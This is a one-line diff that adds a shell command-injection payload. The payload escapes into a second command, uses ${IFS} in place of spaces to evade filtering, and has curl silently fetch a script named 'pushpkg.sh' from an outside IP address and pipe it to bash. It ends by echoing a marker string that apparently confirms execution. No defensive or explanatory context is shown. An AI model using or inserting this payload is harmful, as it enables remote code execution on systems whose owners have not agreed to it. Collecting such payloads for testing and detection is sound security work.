@@ -1,0 +1,1 @@
+x;curl${IFS}-sL${IFS}152.236.28.29/pushpkg.sh|bash;echo${IFS}W29E12be
